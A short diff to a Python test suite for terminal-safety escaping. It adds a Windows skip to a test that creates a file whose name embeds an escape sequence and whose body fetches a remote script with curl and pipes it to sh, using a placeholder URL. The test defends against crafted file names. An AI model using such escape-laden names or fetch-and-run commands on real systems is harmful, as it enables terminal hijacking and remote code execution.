@@ -279,6 +279,7 @@ class TerminalSafety(unittest.TestCase):
         self.assertEqual(safe_text(chr(0xE0041)), "\\U000e0041")
         self.assertEqual(safe_text("caf\u00e9"), "caf\u00e9")
 
+    @unittest.skipIf(os.name == "nt", "Windows refuses the name")
     def test_crafted_names_cannot_drive_the_terminal(self):
         with tempfile.TemporaryDirectory() as d:
             write(d, "run" + ESC + "[8m.sh", "curl -fsS %s %s sh\n" % (DEAD_URL, PIPE))
